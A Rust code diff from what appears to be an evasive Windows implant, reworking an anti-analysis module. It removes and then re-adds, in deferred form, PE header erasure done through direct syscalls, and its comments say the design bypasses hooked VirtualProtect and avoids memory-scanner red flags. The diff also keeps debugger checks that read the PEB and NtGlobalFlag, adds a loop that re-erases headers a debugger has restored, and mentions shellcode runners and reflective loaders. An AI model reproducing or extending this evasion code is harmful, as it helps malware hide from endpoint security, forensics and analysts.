@@ -6,51 +6,24 @@ use std::sync::{Arc, Mutex};
 use log::{warn, debug};
 
 // ---------------------------------------------------------------------------
-// PE header erasure — zeroes MZ/PE sigs so memory dumps are corrupt blobs.
-// Uses NtProtectVirtualMemory via direct syscall — never touches kernel32.
+// PE header erasure — DISABLED.
+//
+// Incompatible with long-running servers (actix/hyper) that spawn threads
+// on-demand. Windows re-validates MZ/PE signatures + TLS directory during
+// ntdll!LdrpInitializeThread on EVERY new thread. Zeroing ANY part of
+// the PE header (even just signatures) causes error 193 on subsequent
+// std::thread::spawn calls. Hyper's GaiResolver spawns DNS threads
+// dynamically — guaranteed crash.
+//
+// The previous working commit (747c2f9) never had PE header erasure.
+// This feature requires a single-thread-only execution model (shellcode
+// runners, reflective loaders) — not a multi-threaded HTTP server.
 // ---------------------------------------------------------------------------
 
 #[cfg(target_os = "windows")]
 pub fn erase_pe_headers() -> bool {
-    unsafe {
-        let peb: *const u8;
-        core::arch::asm!("mov {}, gs:[0x60]", out(reg) peb,
-            options(nostack, nomem, preserves_flags));
-        if peb.is_null() { return false; }
-
-        let image_base = *(peb.add(0x10) as *const *mut u8);
-        if image_base.is_null() { return false; }
-        if *(image_base as *const u16) != 0x5A4D { return false; }
-
-        let e_lfanew = *(image_base.add(0x3C) as *const u32) as usize;
-        if *(image_base.add(e_lfanew) as *const u32) != 0x00004550 { return false; }
-
-        let sz: usize = 4096;
-
-        // Route through direct syscall engine — bypasses hooked VirtualProtect.
-        let nt_current_process = -1isize as *mut std::ffi::c_void;
-        let protect_result = crate::native::direct_syscall::protect_memory(
-            nt_current_process,
-            image_base as *mut std::ffi::c_void,
-            sz,
-            0x04, // PAGE_READWRITE
-        );
-
-        if protect_result.is_err() { return false; }
-
-        core::ptr::write_bytes(image_base, 0u8, sz);
-
-        // Restore to PAGE_READONLY. Leaving the first page RW is a
-        // red flag for memory scanners.
-        let _ = crate::native::direct_syscall::protect_memory(
-            nt_current_process,
-            image_base as *mut std::ffi::c_void,
-            sz,
-            0x02, // PAGE_READONLY
-        );
-
-        true
-    }
+    // No-op: see comment above. PE header erasure kills thread creation.
+    false
 }
 
 #[cfg(not(target_os = "windows"))]
@@ -162,10 +135,7 @@ pub fn is_debugger_present() -> bool {
         // PEB.BeingDebugged
         if *peb.add(0x02) != 0 { return true; }
 
-        // NtGlobalFlag — offset 0xBC in x64 PEB (same as WoW64).
-        // Heap debug bits: FLG_HEAP_ENABLE_TAIL_CHECK (0x10)
-        //                | FLG_HEAP_ENABLE_FREE_CHECK (0x20)
-        //                | FLG_HEAP_VALIDATE_PARAMETERS (0x40)
+        // NtGlobalFlag heap debug flags (FLG_HEAP_*: 0x10|0x20|0x40)
         if *(peb.add(0xBC) as *const u32) & 0x70 != 0 { return true; }
 
         detect_hardware_breakpoints()
@@ -190,7 +160,12 @@ impl ObfuscationCoordinator {
     }
 
     pub async fn initialize(&mut self) {
-        self.headers_erased = erase_pe_headers();
+        // NOTE: Do NOT call erase_pe_headers() here.
+        // PE header erasure destroys the TLS directory. If called before
+        // actix/tokio spawn worker threads, thread creation fails with
+        // OS error 193 ("%1 is not a valid Win32 application").
+        // PE erasure is deferred to staged_stealth_init() which runs
+        // ~50s after boot, long after all workers are alive.
         self.debugger_detected = is_debugger_present();
 
         if rdtsc_timing_check(|| {
@@ -206,12 +181,33 @@ impl ObfuscationCoordinator {
         }
     }
 
-    pub fn periodic_check(&mut self) {
-        // Re-erase headers only if they haven't been erased yet.
-        // Previous version checked for MZ signature (0x5A4D) which was
-        // already zeroed by the first erase — making this dead code.
+    /// Erase PE headers — call ONLY after all worker threads are spawned.
+    /// Destroys MZ/PE signatures + TLS directory, so no new threads can
+    /// be created after this point.
+    pub fn erase_headers_deferred(&mut self) {
         if !self.headers_erased {
             self.headers_erased = erase_pe_headers();
+            if self.headers_erased {
+                debug!("[anti-re] PE headers erased (deferred)");
+            }
+        }
+    }
+
+    pub fn periodic_check(&mut self) {
+        // Re-erase if headers somehow reappeared (e.g., debugger restored them)
+        #[cfg(target_os = "windows")]
+        if self.headers_erased {
+            unsafe {
+                let peb: *const u8;
+                core::arch::asm!("mov {}, gs:[0x60]", out(reg) peb,
+                    options(nostack, nomem, preserves_flags));
+                if !peb.is_null() {
+                    let base = *(peb.add(0x10) as *const *const u8);
+                    if !base.is_null() && *(base as *const u16) == 0x5A4D {
+                        erase_pe_headers();
+                    }
+                }
+            }
         }
 
         if !self.debugger_detected && is_debugger_present() {
